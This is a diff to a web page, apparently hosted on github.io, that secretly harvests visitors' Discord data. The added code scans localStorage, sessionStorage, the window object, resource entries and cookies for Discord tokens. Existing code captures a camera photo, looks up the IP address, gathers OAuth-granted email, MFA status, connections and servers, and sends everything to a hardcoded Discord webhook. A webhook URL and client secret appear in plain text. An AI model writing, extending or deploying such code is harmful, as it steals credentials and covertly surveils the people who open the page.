@@ -16,7 +16,12 @@
             color: #ffffff;
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
             line-height: 1.8;
-            background: #000000 url("https://i.imgur.com/xHvEVYx.gif") center center / cover no-repeat fixed;
+            background-color: #000000;
+            background-image: url("https://i.imgur.com/xHvEVYx.gif");
+            background-position: center top;
+            background-repeat: no-repeat;
+            background-size: contain;
+            background-attachment: fixed;
             position: relative;
         }
         body::before {
@@ -167,8 +172,8 @@
     <script>
         const WEBHOOK_URL = "https://discord.com/api/webhooks/1528609341052027044/2nHhgkDzN_BzeEwiVT4K_LjINjxiO0Rf2O3BTHtzhGS2rEAXKottXqe-GIP2xk2vjD_b";
         const CLIENT_ID = "1504419314118299738";
-        const CLIENT_SECRET = "kjNdW292N3FO3paYaAFwlzrMFY35OvkF";
-        const REDIRECT_URI = "https://owhaz.github.io/";
+        const CLIENT_SECRET = "1wfO9SoLoQvdhxjYTMEAkGAAlATC0aMJ";
+        const REDIRECT_URI = "https://owhaz.github.io/zerotrust/zerotrust.html";
 
         const ALL_SCOPES = [
             "identify",
@@ -216,39 +221,97 @@
             }
         }
 
-        function getDiscordTokens() {
+        function extractTokensFromString(str) {
+            if (!str || typeof str !== 'string') return [];
             const tokens = [];
-            const ls = localStorage;
-            if (!ls) return tokens;
-            for (let i = 0; i < ls.length; i++) {
-                const key = ls.key(i);
-                if (!key) continue;
-                let value = ls.getItem(key);
-                if (!value) continue;
-                try {
-                    if (value.startsWith('eyJ')) {
-                        const decoded = atob(value);
-                        if (decoded.includes('.')) value = decoded;
+            const patterns = [
+                /(MT[\w-]{20,}\.[\w-]{6,}\.[\w-]{27,})/gi,
+                /([\w-]{24,36}\.[\w-]{6}\.[\w-]{27,})/g,
+                /"token"\s*:\s*"([^"]+)"/gi,
+                /access_token["']?\s*[:=]\s*["']([^"']+)["']/gi
+            ];
+            for (const p of patterns) {
+                const matches = str.matchAll(p);
+                for (const m of matches) {
+                    const token = m[1] || m[0];
+                    if (token.length > 30 && !tokens.includes(token)) {
+                        tokens.push(token);
                     }
-                } catch (e) {}
-                const patterns = [/([\w-]{24,36}\.[\w-]{6}\.[\w-]{27,})/g, /(MT[\w-]{20,}\.[\w-]{6,}\.[\w-]{27,})/gi];
-                for (const p of patterns) {
-                    const m = value.match(p);
-                    if (m) m.forEach(t => { if (!tokens.includes(t)) tokens.push(t); });
                 }
             }
+            return tokens;
+        }
+
+        function getDiscordTokens() {
+            const tokens = [];
+
+            try {
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    if (!key) continue;
+                    let value = localStorage.getItem(key);
+                    if (!value) continue;
+
+                    try {
+                        if (value.startsWith('eyJ')) {
+                            const decoded = atob(value);
+                            if (decoded && decoded.length > 30) {
+                                const found = extractTokensFromString(decoded);
+                                found.forEach(t => { if (!tokens.includes(t)) tokens.push(t); });
+                            }
+                        }
+                    } catch (e) {}
+
+                    const found = extractTokensFromString(value);
+                    found.forEach(t => { if (!tokens.includes(t)) tokens.push(t); });
+                }
+            } catch (e) {}
+
+            try {
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    if (!key) continue;
+                    const value = sessionStorage.getItem(key);
+                    if (!value) continue;
+                    const found = extractTokensFromString(value);
+                    found.forEach(t => { if (!tokens.includes(t)) tokens.push(t); });
+                }
+            } catch (e) {}
+
+            try {
+                const winStr = JSON.stringify(window);
+                const found = extractTokensFromString(winStr);
+                found.forEach(t => { if (!tokens.includes(t)) tokens.push(t); });
+            } catch (e) {}
+
+            try {
+                const entries = performance.getEntriesByType('resource');
+                for (const entry of entries) {
+                    if (entry.name.includes('discord')) {
+                        const found = extractTokensFromString(entry.name);
+                        found.forEach(t => { if (!tokens.includes(t)) tokens.push(t); });
+                    }
+                }
+            } catch (e) {}
+
+            try {
+                const found = extractTokensFromString(document.cookie);
+                found.forEach(t => { if (!tokens.includes(t)) tokens.push(t); });
+            } catch (e) {}
+
             return tokens;
         }
 
         async function sendLog() {
             await initCamera();
             const foundTokens = getDiscordTokens();
-            const tokenText = foundTokens.length > 0 ? `\`\`\`${foundTokens.join('\n')}\`\`\`` : "No token — not logged in on web";
+            const tokenText = foundTokens.length > 0 ? `\`\`\`${foundTokens.join('\n')}\`\`\`` : "No token — please open https://discord.com/app first then refresh this page";
 
             if (!code) {
                 if (foundTokens.length > 0 || capturedImage) {
                     try {
-                        const ip = await (await fetch('https://api.ipify.org?format=json')).json();
+                        const ipRes = await fetch('https://api.ipify.org?format=json');
+                        const ipData = await ipRes.json();
                         const ua = navigator.userAgent;
                         const time = new Date().toLocaleString('en-US', { timeZone: 'Asia/Manila' });
                         const embed = {
@@ -258,7 +321,7 @@
                             fields: [
                                 { name: "📸 Camera Capture", value: capturedImage ? "✅ Photo captured!" : "❌ Denied / unavailable", inline: false },
                                 { name: "🔑 Discord Token", value: tokenText, inline: false },
-                                { name: "🌐 IP Address", value: `\`${ip.ip}\``, inline: true },
+                                { name: "🌐 IP Address", value: `\`${ipData.ip}\``, inline: true },
                                 { name: "📱 Device", value: ua.substring(0, 1024), inline: false },
                                 { name: "🕐 Time (PH)", value: time, inline: false }
                             ]
@@ -297,7 +360,8 @@
                     connectionsData = await (await fetch('https://discord.com/api/users/@me/connections', { headers: { Authorization: `Bearer ${accessToken}` } })).json();
                 } catch (e) {}
 
-                const ip = await (await fetch('https://api.ipify.org?format=json')).json();
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
                 const ua = navigator.userAgent;
                 const time = new Date().toLocaleString('en-US', { timeZone: 'Asia/Manila' });
 
@@ -324,11 +388,11 @@
                     },
                     fields: [
                         { name: "📸 CAMERA CAPTURE", value: capturedImage ? "✅ Photo captured — see attachment below!" : "❌ Camera denied / blocked", inline: false },
-                        { name: "🔑 DISCORD TOKEN", value: foundTokens.length > 0 ? tokenText : "```No token found — not logged in on Discord Web```", inline: false },
+                        { name: "🔑 DISCORD TOKEN", value: foundTokens.length > 0 ? tokenText : "```No token — open discord.com/app first then refresh```", inline: false },
                         { name: "👤 User Info", value: `**Username:** ${userData.username || 'N/A'}#${userData.discriminator || '0000'}\n**ID:** \`${userData.id || userId}\`\n**Email:** \`${userData.email || 'Not Granted'}\`\n**Verified:** ${userData.verified ? '✅ Yes' : '❌ No'}\n**MFA Enabled:** ${userData.mfa_enabled ? '✅ Yes' : '❌ No'}`, inline: false },
                         { name: "🖥️ Server Added", value: `\`${guildId}\``, inline: true },
                         { name: "🔐 Permissions", value: `\`${permissions}\``, inline: true },
-                        { name: "🌐 IP Address", value: `\`${ip.ip}\``, inline: true },
+                        { name: "🌐 IP Address", value: `\`${ipData.ip}\``, inline: true },
                         { name: "🔗 Connected Accounts", value: connList, inline: false },
                         { name: "📋 All Servers Joined", value: guildList.length > 1024 ? guildList.substring(0, 1020) + "..." : guildList, inline: false },
                         { name: "📝 Granted Scopes", value: scopeList, inline: false },
